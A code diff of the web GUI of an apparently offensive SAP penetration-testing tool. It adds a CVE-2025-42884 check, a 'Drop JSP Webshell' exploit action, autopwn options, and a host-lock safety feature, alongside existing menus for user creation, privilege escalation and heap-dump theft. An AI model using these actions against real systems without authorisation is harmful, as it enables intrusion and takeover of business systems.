@@ -1105,6 +1105,7 @@ body {
       <div class="dd-item" onclick="checkAllGateways()">&#128272; Check All GW Vulnerabilities</div>
       <div class="dd-item" onclick="checkAllBetrusted()">&#128272; Check All 10KBlaze (MS Betrusted)</div>
       <div class="dd-item" onclick="checkAllCve31324()">&#128272; Check All CVE-2025-31324 (Java VisualComposer)</div>
+      <div class="dd-item" onclick="checkAllCve42884()">&#128272; Check All CVE-2025-42884 (Java EP PCM JNDI inj.)</div>
       <div class="dd-item" onclick="checkAllCve6287()">&#128272; Check All CVE-2020-6287 (RECON)</div>
       <div class="dd-item" onclick="checkAllCve22536()">&#128272; Check All CVE-2022-22536 (ICMAD)</div>
       <div class="dd-item" onclick="checkAllCve58240()">&#128272; Check All CVE-2026-58240 (MS ASCS_GW rogue reg.)</div>
@@ -1120,6 +1121,7 @@ body {
       <div class="dd-item" onclick="showCreatedUsers()">&#128203; View Created Users</div>
       <div class="dd-item" onclick="showCreatedDestinations()">&#128203; View Created TCP/IP Destinations</div>
       <div class="dd-item" onclick="clearCreatedDestinations()">&#128465; Clear TCP/IP Destinations List</div>
+      <div class="dd-item" onclick="showLockWhitelistModal()" title="Edit the auto-lock whitelist — hosts matching a pattern are auto-locked on discovery and excluded from scanning (issue #85).  Same action as the empty-canvas right-click menu.">&#128274; Auto-Lock Whitelist&hellip;</div>
       <div class="dd-sep"></div>
       <div class="dd-header">Add / configure</div>
       <div class="dd-item" onclick="showConfigureSncModal()">&#128274; Configure SNC</div>
@@ -1414,6 +1416,11 @@ body {
   <!-- Top-level quick actions -->
   <div class="ctx-item" data-action="details">&#128269; View System Details</div>
   <div class="ctx-item" data-action="findings">&#128203; View Findings</div>
+  <!-- Issue #85 — host-lock guardrail.  NOT a write-op (locking is a SAFETY
+       action that stays available in read-only mode).  showCtxMenu shows
+       exactly one of these based on the node's derived lock state. -->
+  <div class="ctx-item" id="ctx-lock-host" data-action="lock_host" title="LOCK this host: exclude it from ALL further automated contact — scanning, probing, RFC, vuln checks, exploitation, propagation — while keeping it visible on the map and in the report. Host-scoped: every SID on this host is covered. Locking never cleans up planted artifacts.">&#128274; Lock Host (exclude from contact)</div>
+  <div class="ctx-item" id="ctx-unlock-host" data-action="unlock_host" title="UNLOCK this host to re-arm live testing. Requires a recorded reason (team / compliance traceability).">&#128275; Unlock Host (requires reason)&hellip;</div>
   <div class="ctx-item" data-action="blast_radius_forward" title="Flood every system reachable FROM this node, ring by ring, colour-graded by hop distance (issue #197).  'Own this box, own all of that.'  Read-only view over the RFC/trust graph — no exploitation.">&#128165; Blast Radius (reachable from here)</div>
   <div class="ctx-item" data-action="blast_radius_inverse" title="Flood every system that can reach THIS node — the exposure cone of a crown jewel (issue #197).  'Who can get to me?'  Read-only view over the RFC/trust graph.">&#127919; Exposure Cone (who can reach this)</div>
   <div class="ctx-item write-op" data-action="wd_admin_creds">&#128273; Add WD admin credentials (webadm / pull backend table)</div>
@@ -1424,6 +1431,7 @@ body {
   <div class="ctx-group">
     <div class="ctx-item">&#128225; Scanning</div>
     <div class="ctx-sub">
+      <div class="ctx-item" data-action="deep_scan">&#128260; Deep Scan (full SAPology)</div>
       <div class="ctx-item" data-action="standard_scan">&#128270; Standard Scan (fingerprint host)</div>
       <div class="ctx-item write-op" data-action="analyse_capabilities">&#128201; Analyse User Capabilities</div>
       <div class="ctx-item" data-action="rfc_system_info">&#128225; RFC System Info</div>
@@ -1432,12 +1440,12 @@ body {
       <div class="ctx-item" data-action="check_ms">&#128270; Check MS Betrusted &mdash; 10KBlaze (CVE-2020-6207)</div>
       <div class="ctx-item" data-action="check_cve_58240">&#128270; Check CVE-2026-58240 (MS ASCS_GW rogue reg.)</div>
       <div class="ctx-item" data-action="check_cve_31324">&#128270; Check CVE-2025-31324 (Java VisualComposer)</div>
+      <div class="ctx-item" data-action="check_cve_42884" title="NON-DESTRUCTIVE.  Probes the Enterprise Portal PCM admin SOAP web service (DefaultService_PcmSi) on the AS Java HTTP port: fetches the binding WSDL (unauth check) and runs a JNDI timing oracle (does an attacker-set java.naming.provider.url make the node dial an outbound socket from new InitialContext(env)?).  Sends only benign SOAP calls + loopback latency probes — no serialized object.  Verdict JNDI_INJECTION_LIVE = unauth + unpatched for Note 3660969.  Java-only.">&#128270; Check CVE-2025-42884 (Java EP PCM JNDI inj.)</div>
       <div class="ctx-item" data-action="check_cve_6287">&#128270; Check CVE-2020-6287 (RECON)</div>
       <div class="ctx-item" data-action="check_cve_22536">&#128270; Check CVE-2022-22536 (ICMAD smuggle)</div>
       <div class="ctx-item" data-action="wd_rediscover">&#128260; Rediscover WD topology (cache + backends)</div>
       <div class="ctx-item" data-action="check_linux_lpe">&#128275; Check Linux Root LPE (Copy Fail / pedit-COW / Dirty Frag)</div>
       <div class="ctx-item" data-action="check_windows_lpe">&#128274; Check Windows SYSTEM LPE (auto: EfsPotato / GodPotato / MiniPlasma)</div>
-      <div class="ctx-item" data-action="deep_scan">&#128260; Deep Scan (full SAPology)</div>
       <div class="ctx-item" data-action="retrieve_rfcs">&#128225; Retrieve RFC Connections</div>
       <div class="ctx-item" data-action="read_java_destinations">&#128225; Read Java JCo Destinations</div>
       <div class="ctx-item" data-action="tms_discover">&#128225; Discover TMS topology (TMSMCONF/TMSCSYS)</div>
@@ -1467,6 +1475,7 @@ body {
       <div class="ctx-item" data-action="exploit_cve_58240_unregister">&#128245; Unregister Rogue ASCS Gateway (cleanup)</div>
       <div class="ctx-item" data-action="create_user_java">&#128100; Create User (Java UME)</div>
       <div class="ctx-item" data-action="exploit_cve_31324_drop">&#128272; Drop JSP Webshell (CVE-2025-31324)</div>
+      <div class="ctx-item" data-action="exploit_cve_42884_drop" title="Drop a JSP webshell via one CVE-2025-42884 blind fire.  Writes the tiny (838 B) JSP to the derived irj/root with a single PowerShell -EncodedCommand WriteAllBytes, then verifies it over HTTP.  Afterwards the OS Command Terminal, File Browser and Create-User (Java UME) all work with CAPTURED output through that webshell.  Windows targets only (the single-shot write is Windows-specific).  Remember to remove the file when done.">&#128272; Drop JSP Webshell (CVE-2025-42884)</div>
       <div class="ctx-item" data-action="wd_admin_probe_defaults">&#128270; Probe WD admin default credentials</div>
       <div class="ctx-item" data-action="icmad_acl_bypass">&#9889; ICMAD ACL Bypass Sweep (CVE-2022-22536)</div>
       <div class="ctx-item" data-action="icmad_heapdump_pull">&#128190; ICMAD &#8594; Pull Heap Dump (HPROF)</div>
@@ -1655,6 +1664,7 @@ body {
   <div class="ctx-item" id="map-ctx-check-all-gw" data-action="map_check_all_gw">&#128272; Check All GW Vulnerabilities</div>
   <div class="ctx-item" id="map-ctx-check-all-betrusted" data-action="map_check_all_betrusted">&#128272; Check All 10KBlaze (MS Betrusted)</div>
   <div class="ctx-item" id="map-ctx-check-all-cve-31324" data-action="map_check_all_cve_31324">&#128272; Check All CVE-2025-31324 (Java VisualComposer)</div>
+  <div class="ctx-item" id="map-ctx-check-all-cve-42884" data-action="map_check_all_cve_42884">&#128272; Check All CVE-2025-42884 (Java EP PCM JNDI inj.)</div>
   <div class="ctx-item" id="map-ctx-check-all-cve-6287" data-action="map_check_all_cve_6287">&#128272; Check All CVE-2020-6287 (RECON)</div>
   <div class="ctx-item" id="map-ctx-check-all-cve-22536" data-action="map_check_all_cve_22536">&#128272; Check All CVE-2022-22536 (ICMAD)</div>
   <div class="ctx-item" id="map-ctx-check-all-cve-58240" data-action="map_check_all_cve_58240">&#128272; Check All CVE-2026-58240 (MS ASCS_GW rogue reg.)</div>
@@ -1662,6 +1672,7 @@ body {
   <div class="ctx-item" id="map-ctx-check-all-snc" data-action="map_check_all_snc">&#128274; Check All SNC Posture</div>
   <div class="ctx-item" data-action="map_attack_coverage">&#9876;&#65039; ATT&amp;CK Coverage Matrix</div>
   <div class="ctx-item" data-action="map_analyze_chains">&#128279; Analyze Trust Chains</div>
+  <div class="ctx-item" data-action="map_lock_whitelist" title="Edit the auto-lock whitelist — hosts matching a pattern are auto-locked on discovery and excluded from scanning (issue #85).">&#128274; Auto-Lock Whitelist&hellip;</div>
   <div class="ctx-sep"></div>
   <div class="ctx-item" data-action="map_fit">&#128208; Fit to Window</div>
   <div class="ctx-item" data-action="map_reset_layout">&#128260; Reset Layout</div>
@@ -1766,6 +1777,12 @@ body {
 <!-- SAP(Host)Control Context Menu (#91) -->
 <div class="ctx-menu" id="hostcontrol-ctx-menu">
   <div class="ctx-item" data-action="hostcontrol_details">&#128269; View Host Agent Details</div>
+  <div class="ctx-sep"></div>
+  <div class="ctx-item" data-action="hostcontrol_blast_forward" title="Blast radius: flood every SAP system this Host Agent reaches. An OS shell as &lt;sid&gt;adm/sapadm (SAPHostControl.CGI) owns the whole host, hence every co-located SAP instance and everything those reach onward (#91). Needs a confirmed OS-exec / pwned Host Agent to show anything.">&#128165; Blast Radius (reachable from here)</div>
+  <div class="ctx-item" data-action="hostcontrol_analyze_chains" title="Run landscape-wide trust-chain analysis. Host Agents that confer OS-exec now participate as chain origins, so a chain can start at this box and pivot into co-located SAP systems.">&#128279; Analyze Trust Chains</div>
+  <div class="ctx-sep"></div>
+  <div class="ctx-item" id="hc-ctx-lock" data-action="lock_host" title="LOCK this host: exclude the Host Agent AND every co-located SAP system on this box from all further automated contact, while keeping it visible on the map and in the report.">&#128274; Lock Host (exclude from contact)</div>
+  <div class="ctx-item" id="hc-ctx-unlock" data-action="unlock_host" title="UNLOCK this host: re-arm live testing against the Host Agent and co-located systems. Requires a recorded reason.">&#128275; Unlock Host (requires reason)</div>
 </div>
 
 <!-- SAP Cloud Connector Context Menu -->
@@ -1799,6 +1816,9 @@ body {
     </div>
   </div>
   <div class="ctx-sep"></div>
+  <div class="ctx-item" id="scc-ctx-lock" data-action="scc_lock" title="LOCK this Cloud Connector: exclude it AND every co-located SAP system on this box from all further automated contact, while keeping it visible on the map and in the report.">&#128274; Lock (exclude from contact)</div>
+  <div class="ctx-item" id="scc-ctx-unlock" data-action="scc_unlock" title="UNLOCK this Cloud Connector: re-arm live testing. Requires a recorded reason.">&#128275; Unlock (requires reason)</div>
+  <div class="ctx-sep"></div>
   <div class="ctx-item" data-action="scc_delete" style="color:#f85149">&#128465; Remove from Map</div>
 </div>
 
@@ -1814,6 +1834,9 @@ body {
   <div class="ctx-item" data-action="btp_copy_uuid">&#128203; Copy Subaccount UUID</div>
   <div class="ctx-item" data-action="btp_copy_subdomain">&#128203; Copy Subdomain</div>
   <div class="ctx-item" data-action="btp_copy_region">&#128203; Copy Region</div>
+  <div class="ctx-sep"></div>
+  <div class="ctx-item" id="btp-ctx-lock" data-action="btp_lock" title="LOCK this BTP subaccount: exclude it from all further automated region-API contact (destination / credential pulls), while keeping it visible on the map and in the report.">&#128274; Lock (exclude from contact)</div>
+  <div class="ctx-item" id="btp-ctx-unlock" data-action="btp_unlock" title="UNLOCK this BTP subaccount: re-arm region-API contact. Requires a recorded reason.">&#128275; Unlock (requires reason)</div>
   <div class="ctx-sep"></div>
   <div class="ctx-item" data-action="btp_remove" style="color:#f85149">&#128465; Remove from Map</div>
 </div>
@@ -2510,6 +2533,7 @@ body {
       <label class="autopwn-cb"><input type="checkbox" id="vsel-gw" checked> RFC Gateway Vulnerability (every SAP)</label>
       <label class="autopwn-cb"><input type="checkbox" id="vsel-ms" checked> MS Betrusted / CVE-2020-6207 (every SAP)</label>
       <label class="autopwn-cb"><input type="checkbox" id="vsel-cve-31324" checked> CVE-2025-31324 — VisualComposer JSP unauth (Java only)</label>
+      <label class="autopwn-cb"><input type="checkbox" id="vsel-cve-42884" checked> CVE-2025-42884 — Enterprise Portal PCM JNDI inj. (Java only)</label>
       <label class="autopwn-cb"><input type="checkbox" id="vsel-cve-6287" checked> CVE-2020-6287 — RECON (Java only)</label>
       <label class="autopwn-cb"><input type="checkbox" id="vsel-cve-22536" checked> CVE-2022-22536 — ICMAD smuggle (ABAP / Java / WD)</label>
       <label class="autopwn-cb"><input type="checkbox" id="vsel-cve-58240" checked> CVE-2026-58240 — MS ASCS_GW rogue registration (ABAP only)</label>
@@ -2906,6 +2930,41 @@ body {
   </div>
 </div>
 
+<!-- Auto-Lock Whitelist Modal (issue #85) -->
+<div class="modal-overlay" id="lock-whitelist-modal">
+  <div class="modal" style="min-width:460px">
+    <h3>&#128274; Auto-Lock Whitelist</h3>
+    <p style="font-size:12px;color:#8b949e;margin-bottom:10px">
+      A discovered host matching any pattern below is <b>auto-locked</b> —
+      excluded from all further automated contact (scan, probe, RFC, exploit,
+      propagate) while staying visible on the map — and is dropped <b>before
+      scanning</b>. Patterns are a hostname, a dot-anchored domain
+      (<code>support.sap.com</code> also covers <code>*.support.sap.com</code>),
+      or a CIDR (<code>10.0.0.0/24</code>). Removing a pattern does <b>not</b>
+      unlock a host already locked by it (unlocking needs a recorded reason);
+      it only stops the next discovery from re-locking it.
+    </p>
+    <div id="lock-whitelist-list" style="max-height:240px;overflow:auto;border:1px solid #30363d;border-radius:6px;padding:4px;margin-bottom:10px;background:#0d1117"></div>
+    <div class="form-row" style="display:flex;gap:6px;align-items:center">
+      <input type="text" id="lock-whitelist-input" placeholder="e.g. apps.support.sap.com or 10.0.0.0/24" style="flex:1"
+             onkeydown="if(event.key==='Enter'){event.preventDefault();addLockWhitelistPattern();}">
+      <button class="btn btn-primary" onclick="addLockWhitelistPattern()">Add</button>
+    </div>
+    <div style="margin-top:6px;font-size:12px;color:#8b949e">
+      <label style="cursor:pointer;user-select:none">
+        <input type="checkbox" id="lock-whitelist-global" style="vertical-align:middle;margin-right:4px">
+        Make <b>permanent</b> across all SAPMAP sessions
+        <span style="color:#6e7681">(saved to
+        <code>states/.sapmap_lock_whitelist.json</code>; survives
+        reloading other engagements)</span>
+      </label>
+    </div>
+    <div class="form-actions">
+      <button class="btn" onclick="closeModal('lock-whitelist-modal')">Close</button>
+    </div>
+  </div>
+</div>
+
 <!-- Set Default Password Modal -->
 <div class="modal-overlay" id="password-modal">
   <div class="modal" onkeydown="if(event.key==='Enter'){event.preventDefault();setDefaultPassword();}">
@@ -3225,6 +3284,7 @@ body {
     <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-gw" checked> Gateway SAPXPG</label>
     <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-10k"> 10KBlaze (MS betrusted, SAP Note 2890213) — slow, off by default</label>
     <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-31324" checked> CVE-2025-31324 (VisualComposer RCE)</label>
+    <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-42884" checked> CVE-2025-42884 (EP PCM JNDI inj., Note 3660969)</label>
     <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-recon" checked> CVE-2020-6287 (RECON)</label>
     <label class="autopwn-cb"><input type="checkbox" id="apwn-dpmon-sapstar" checked> dpmon virtual SAP* (kernel &ge; 790, ABAP only)</label>
 
@@ -3982,13 +4042,86 @@ const PILL_LABELS = {
   'HANA': 'HANA', 'MAXDB': 'MaxDB', 'MSSQL': 'MSSQL',
   'ORACLE': 'Oracle', 'DB2': 'DB2'
 };
+// SAP instance-role descriptions (#248 / #249).  Mirrors INSTANCE_ROLE_LABELS
+// in modules/core/sapmap_models.py — kept in sync by the parity test in
+// tests/test_instance_roles_248.py.  ASCS/SCS wording lists the two services
+// the central-services instance runs (Message Server + Enqueue).
+const INSTANCE_ROLE_LABELS = {
+  'ASCS': 'ABAP Central Services (Message Server + Enqueue)',
+  'SCS':  'Java Central Services (Message Server + Enqueue)',
+  'ERS':  'Enqueue Replication Server',
+  'PAS':  'Primary Application Server',
+  'AAS':  'Additional Application Server',
+  'J':    'Java Application Server',
+  'G':    'Standalone Gateway',
+  'W':    'Web Dispatcher',
+  'HDB':  'HANA Database',
+  'SMDA': 'Diagnostics Agent'
+};
+
+// Canonical per-port descriptions (#249).  Mirrors SAP_PORT_SCHEME in
+// modules/core/sap_port_scheme.py — kept in sync by the parity test in
+// tests/test_port_scheme_249.py.  Used to label the pills in the Details
+// panel's Open Ports section so an operator can see at a glance which
+// SAP component each number belongs to.
+const SAP_PORT_SCHEME_JS = [
+  ['dispatcher',      'base+NN', 3200,  0, 'SAP Dispatcher (DIAG, sapdp<NN>)'],
+  ['gateway',         'base+NN', 3300,  0, 'SAP Gateway (plaintext RFC, sapgw<NN>)'],
+  ['gateway_snc',     'base+NN', 4800,  0, 'SAP Gateway (SNC-wrapped RFC, sapgw<NN>s)'],
+  ['sapms',           'base+NN', 3600,  0, 'Message Server — external (sapms<SID>; SAP GUI logon-group broadcast)'],
+  ['ms_internal',     'base+NN', 3900,  0, 'Message Server — internal (rdisp/msserv_internal; betrusted vector)'],
+  ['ms_http',         'base+NN', 8100,  0, 'Message Server HTTP (logon-group browse; /msgserver/*)'],
+  ['icm_http',        'base+NN', 8000,  0, 'ICM HTTP'],
+  ['icm_https',       'base+NN', 44300, 0, 'ICM HTTPS'],
+  ['sapstartsrv',     '5NN',     50000, 13, 'sapstartsrv / SAPControl SOAP (HTTP)'],
+  ['sapstartsrv_s',   '5NN',     50000, 14, 'sapstartsrv / SAPControl SOAP (HTTPS)'],
+  ['j2ee_http',       '5NN',     50000, 0,  'AS Java HTTP (ICM/J2EE)'],
+  ['j2ee_https',      '5NN',     50000, 1,  'AS Java HTTPS (ICM/J2EE)'],
+  ['p4',              '5NN',     50000, 4,  'AS Java P4 (RMI / JNDI)'],
+  ['ers_repl',        '5NN',     50000, 16, 'Enqueue Replication (ERS replica catch-up)'],
+  ['hana_sysdb',      '3NN',     30000, 13, 'HANA SQL — SystemDB (MDC) / indexserver on single-container'],
+  ['hana_indexserver','3NN',     30000, 15, 'HANA SQL — single-container indexserver (or MDC compat endpoint)'],
+];
+
+// Describe a port given the SAP instance number it belongs to.  Returns
+// '' when nothing in the canonical table matches.  The GUI uses this
+// for pill tooltips in the Open Ports section (#249) — an operator
+// hovering 3NN15 sees "single-container indexserver" instead of the
+// previous (wrong) "tenant" label.
+function describeSapPort(port, instNr) {
+  const nn = parseInt(instNr, 10);
+  if (isNaN(nn) || nn < 0 || nn > 99) return '';
+  for (const [, formula, base, offset, desc] of SAP_PORT_SCHEME_JS) {
+    let p;
+    if (formula === 'base+NN') p = base + nn;
+    else if (formula === '5NN') p = 50000 + nn * 100 + offset;
+    else if (formula === '3NN') p = 30000 + nn * 100 + offset;
+    else continue;
+    if (p === port) return desc;
+  }
+  return '';
+}
 
 // --- API helpers ---
 async function api(method, path, body) {
   const opts = { method, headers: { 'Content-Type': 'application/json' } };
   if (body) opts.body = JSON.stringify(body);
   const res = await fetch('/api/' + path, opts);
-  return res.json();
+  let data;
+  try { data = await res.json(); } catch (_) { data = {}; }
+  // Issue #85 — a locked host refuses every active route with 423.  Surface
+  // it uniformly here (every caller, no per-call wiring) so the block is
+  // never silent.  Still return the body, so callers that inspect r.error
+  // keep working unchanged.
+  if (res.status === 423 && data && data.error === 'host_locked') {
+    try {
+      showToast('&#128274; <b>Action blocked</b> — this host is LOCKED'
+        + (data.reason ? ': ' + escHtml(data.reason) : '')
+        + '.<br>Right-click the node &rarr; <b>Unlock Host</b> (with a '
+        + 'recorded reason) to re-arm live testing.');
+    } catch (_) {}
+  }
+  return data;
 }
 
 // --- Scan control ---
@@ -4194,6 +4327,8 @@ async function pollUpdates() {
         if (oldHc[h] && oldHc[h]._x != null) {
           state.host_control_nodes[h]._x = oldHc[h]._x;
           state.host_control_nodes[h]._y = oldHc[h]._y;
+          // carry the pin flag so a dragged Host Agent is not re-flowed.
+          if (oldHc[h]._userPlaced) state.host_control_nodes[h]._userPlaced = true;
         }
       }
       // Issue #2 (item 3) — detect a growth in the open panel's
@@ -4472,9 +4607,10 @@ function _isBareAwsDefaultNode(n) {
     || (n.created_users || []).length
     || (n.findings || []).length
     || n.gw_vulnerable || n.ms_vulnerable
-    || n.cve_2025_31324_vulnerable || n.cve_2020_6287_vulnerable
+    || n.cve_2025_31324_vulnerable || n.cve_2025_42884_vulnerable || n.cve_2020_6287_vulnerable
     || n.cve_2022_22536_vulnerable
-    || anyRealPort);
+    || anyRealPort
+    || n.locked);   // issue #85: a locked placeholder stays visible
   return !hasEnrichment;
 }
 
@@ -4647,6 +4783,91 @@ function updateMap() {
     // Advance the global cursor past this zone for the next group
     cursorX = Math.max(cursorX, zoneX + BOX_W + ZONE_GAP);
   });
+
+  // ------------------------------------------------------------------
+  // SAP Host Agent placement (#91 follow-up).  None of the layout
+  // functions — Hierarchy (the default view), Circle, Star, Stack,
+  // Fixed-Columns, Rings — position host_control nodes, so left to the
+  // generic zone stacker they were stranded far below the host (and, on
+  // a scan, could land on top of the Cloud Connector when discovery
+  // order placed them before the SAP boxes settled).  Re-flow each one
+  // here on EVERY render so it stays grouped with its host: directly
+  // below the host's Cloud Connector when there is one, otherwise below
+  // the host's rightmost SAP box.  Dragging a Host Agent pins it
+  // (_userPlaced), after which this leaves it where the operator put it.
+  // ------------------------------------------------------------------
+  if (hcKeys.length) {
+    const _hostKeyOf = o => {
+      const cand = [o.ip, o.hostname, o.host]
+        .map(s => (s || '').trim()).filter(Boolean);
+      for (const c of cand) if (IP_RE_LO.test(c)) return c;
+      return (cand[0] || '').toLowerCase();
+    };
+    const sccByHost = {}, sapByHost = {};
+    for (const h in sccNodes) {
+      const sn = sccNodes[h];
+      if (sn._x == null) continue;
+      const k = _hostKeyOf(sn);
+      (sccByHost[k] = sccByHost[k] || []).push(sn);
+    }
+    for (const sid in nodes) {
+      const nn = nodes[sid];
+      if (nn._x == null) continue;
+      const k = _hostKeyOf(nn);
+      (sapByHost[k] = sapByHost[k] || []).push(nn);
+    }
+    // Boxes already on the canvas.  The fixed below-SCC / below-SAP offset
+    // doesn't know how Hierarchy (or another layout) packed its layers, so
+    // after placing a Host Agent we nudge it straight DOWN out of any
+    // collision.  Vertical-only, so it never drifts into a neighbouring
+    // host's column.  Pinned Host Agents stay put — others must dodge them.
+    const _occupied = [];
+    for (const sid in nodes) if (nodes[sid]._x != null) _occupied.push(nodes[sid]);
+    for (const h in sccNodes) if (sccNodes[h]._x != null) _occupied.push(sccNodes[h]);
+    const _btpN = mapState.btp_subaccounts || {};
+    for (const u in _btpN) if (_btpN[u]._x != null) _occupied.push(_btpN[u]);
+    for (const h in hcNodes) {
+      if (hcNodes[h]._userPlaced && hcNodes[h]._x != null) _occupied.push(hcNodes[h]);
+    }
+    const _hits = (x, y) => _occupied.some(o =>
+      Math.abs(o._x - x) < BOX_W && Math.abs(o._y - y) < BOX_H);
+
+    const _placedInHost = {};   // host key -> accessories stacked so far
+    Object.keys(hcNodes).sort().forEach(h => {
+      const hn = hcNodes[h];
+      if (hn._userPlaced) return;              // operator pinned it
+      const k = _hostKeyOf(hn);
+      const idx = _placedInHost[k] || 0;
+      const scc = (sccByHost[k] || [])[0];
+      if (scc) {
+        // Stack below the Cloud Connector (and below any Host Agent
+        // already placed under it this render).
+        hn._x = scc._x;
+        hn._y = scc._y + (idx + 1) * (BOX_H + MARGIN);
+      } else {
+        const sap = sapByHost[k] || [];
+        if (sap.length) {
+          // No Cloud Connector on this host — drop the Host Agent just
+          // below the host's rightmost SAP box.  Vertical only: it never
+          // extends past the zone's right edge, so it can't collide with
+          // the next host's cluster (a horizontal "beside" placement did).
+          const rightX = Math.max.apply(null, sap.map(s => s._x));
+          const maxY = Math.max.apply(null, sap.map(s => s._y));
+          hn._x = rightX;
+          hn._y = maxY + (idx + 1) * (BOX_H + MARGIN);
+        } else if (hn._x == null) {
+          hn._x = MARGIN;
+          hn._y = MARGIN + TOP_TIER_H;
+        }
+      }
+      if (hn._x != null) {
+        let _g = 0;
+        while (_hits(hn._x, hn._y) && _g++ < 24) hn._y += BOX_H + MARGIN;
+        _occupied.push(hn);   // later Host Agents avoid this one too
+      }
+      _placedInHost[k] = idx + 1;
+    });
+  }
 
   // BTP cloud tier: place subaccount nodes in a horizontal strip at
   // the top of the canvas.  Manually-positioned nodes are left alone.
@@ -5550,7 +5771,7 @@ function updateMap() {
     if (n.is_production) fill = '#4a1a1a';
     else if (Object.keys(n.clients || {}).length > 0) fill = '#4a3a1a';
 
-    if (n.pwned || n.has_critical_finding || n.gw_vulnerable || n.ms_vulnerable || n.cve_2025_31324_vulnerable || n.cve_2020_6287_vulnerable || n.cve_2022_22536_vulnerable) { borderColor = '#8b0000'; borderWidth = 6; }
+    if (n.pwned || n.has_critical_finding || n.gw_vulnerable || n.ms_vulnerable || n.cve_2025_31324_vulnerable || n.cve_2025_42884_vulnerable || n.cve_2020_6287_vulnerable || n.cve_2022_22536_vulnerable) { borderColor = '#8b0000'; borderWidth = 6; }
     // Password-spray hit without SAP_ALL (issue #69, PR5-de-gate).
     // The authority probe tiers each hit: sap_all upgrades
     // node.pwned=True above (red), privileged shows orange rim,
@@ -5610,9 +5831,9 @@ function updateMap() {
     }
 
     // Node group
-    html += `<g class="node-box" data-sid="${sid}" ${isFading ? `opacity="${nodeOpacity.toFixed(2)}"` : ''} ` +
-      `onmousedown="startDrag(event,'${sid}')" ` +
-      `oncontextmenu="showCtxMenu(event,'${sid}')" >`;
+    html += `<g class="node-box" data-sid="${escHtml(sid)}" ${isFading ? `opacity="${nodeOpacity.toFixed(2)}"` : ''} ` +
+      `onmousedown="startDrag(event,'${escJsq(sid)}')" ` +
+      `oncontextmenu="showCtxMenu(event,'${escJsq(sid)}')" >`;
 
     // Box
     html += `<rect x="${x}" y="${y}" width="${BOX_W}" height="${BOX_H}" ` +
@@ -5670,6 +5891,18 @@ function updateMap() {
     // outside the box (mirror of the finding badge in the top-left).
     if (n.pwned) {
       html += pwnedTagSvg(x + BOX_W + 8, y);
+    }
+    // Issue #85 — host-lock padlock.  A locked system stays fully drawn
+    // (locked hosts remain visible on the map); the padlock + tooltip flag
+    // that it is excluded from all further automated contact.
+    if (n.locked) {
+      html += `<text x="${x+16}" y="${y+BOX_H-11}" font-size="18"`
+           + ` fill="#f0b429" stroke="#0d1117" stroke-width="2.5"`
+           + ` paint-order="stroke" dominant-baseline="middle">&#128274;`
+           + `<title>LOCKED`
+           + `${n.lock_auto ? ' — auto (whitelist)' : ''}`
+           + `${n.lock_reason ? ': ' + escHtml(n.lock_reason) : ''}`
+           + ` — excluded from further automated contact.</title></text>`;
     }
     // Root badge — shown when ANY of the Linux LPE techniques
     // (Copy Fail / pedit-COW / Dirty Frag) has obtained root.
@@ -5739,12 +5972,18 @@ function updateMap() {
         `<animateTransform attributeName="transform" type="rotate" from="0 ${cx} ${y+14}" to="360 ${cx} ${y+14}" dur="1s" repeatCount="indefinite" /></circle>`;
     }
 
-    // Instance info
+    // Instance info — annotate with each instance's SAP role (#248) when
+    // known: "PAS 00, ASCS 01" instead of a bare "00, 01".  Falls back to the
+    // plain instance_nr when role is empty (unknown stack / UI-only entries).
     let ty = y + 38;
     const instances = n.instances || [];
-    const instNrs = instances.map(i => i.instance_nr).filter(i => i !== 'XX').sort();
-    if (instNrs.length > 0) {
-      html += `<text x="${x+10}" y="${ty}" fill="#8b949e" font-size="10" font-family="monospace">Inst: ${escHtml(instNrs.join(', '))}</text>`;
+    const _instLabelled = instances
+      .filter(i => i.instance_nr !== 'XX')
+      .sort((a, b) => String(a.instance_nr).localeCompare(String(b.instance_nr)))
+      .map(i => i.instance_type ? `${i.instance_type} ${i.instance_nr}`
+                                : String(i.instance_nr));
+    if (_instLabelled.length > 0) {
+      html += `<text x="${x+10}" y="${ty}" fill="#8b949e" font-size="10" font-family="monospace">Inst: ${escHtml(_instLabelled.join(', '))}</text>`;
       ty += 14;
     }
 
@@ -5834,6 +6073,7 @@ function updateMap() {
     if (n.gw_vulnerable) vulnList.push('Gateway SAPXPG (unauth RCE)');
     if (n.ms_vulnerable) vulnList.push('MS betrusted (CVE-2020-6207)');
     if (isJava && n.cve_2025_31324_vulnerable) vulnList.push('CVE-2025-31324 (Java VisualComposer)');
+    if (isJava && n.cve_2025_42884_vulnerable) vulnList.push('CVE-2025-42884 (Java EP PCM JNDI inj.)');
     if (isJava && n.cve_2020_6287_vulnerable) vulnList.push('CVE-2020-6287 (RECON)');
     if (n.cve_2022_22536_vulnerable) vulnList.push('CVE-2022-22536 (ICMAD)');
     const vulnCount = vulnList.length;
@@ -5882,7 +6122,7 @@ function updateMap() {
   sccKeys.forEach(host => {
     const sn = sccNodes[host];
     const x = sn._x || 0, y = sn._y || 0;
-    const dragId = 'scc:' + host.replace(/'/g, "\\'");
+    const dragId = 'scc:' + host;
     const sccFill = '#0d2a2e';        // dark teal-tinted fill
     const sccStroke = '#046c7a';      // matches CLOUD_CONNECTOR pill
     const cveCount = ((sn.cves_confirmed || []).length + (sn.cves_suspected || []).length);
@@ -5890,9 +6130,9 @@ function updateMap() {
     const borderW = sn.pwned ? 6 : 4;
 
     html += `<g class="node-box" data-host="${escHtml(host)}" `
-         + `onmousedown="startDrag(event,'${dragId}')" `
-         + `oncontextmenu="showSCCCtxMenu(event,'${escHtml(host)}')" `
-         + `onclick="showSCCDetail('${escHtml(host)}')">`;
+         + `onmousedown="startDrag(event,'${escJsq(dragId)}')" `
+         + `oncontextmenu="showSCCCtxMenu(event,'${escJsq(host)}')" `
+         + `onclick="showSCCDetail('${escJsq(host)}')">`;
 
     // Hexagon path — flat-top hex inscribed in BOX_W x BOX_H
     const hx = x, hy = y, hw = BOX_W, hh = BOX_H;
@@ -5910,6 +6150,18 @@ function updateMap() {
     // POWNED tag (top-right, mirroring SAP nodes)
     if (sn.pwned) {
       html += pwnedTagSvg(x + BOX_W + 8, y);
+    }
+    // Issue #85 — host-lock padlock (left of the box; the hex's bottom corners
+    // already carry the CVE / PP badges).  A locked Cloud Connector stays fully
+    // drawn; the padlock flags it as excluded from further automated contact.
+    if (sn.locked) {
+      html += `<text x="${x-10}" y="${y+22}" font-size="18" text-anchor="end"`
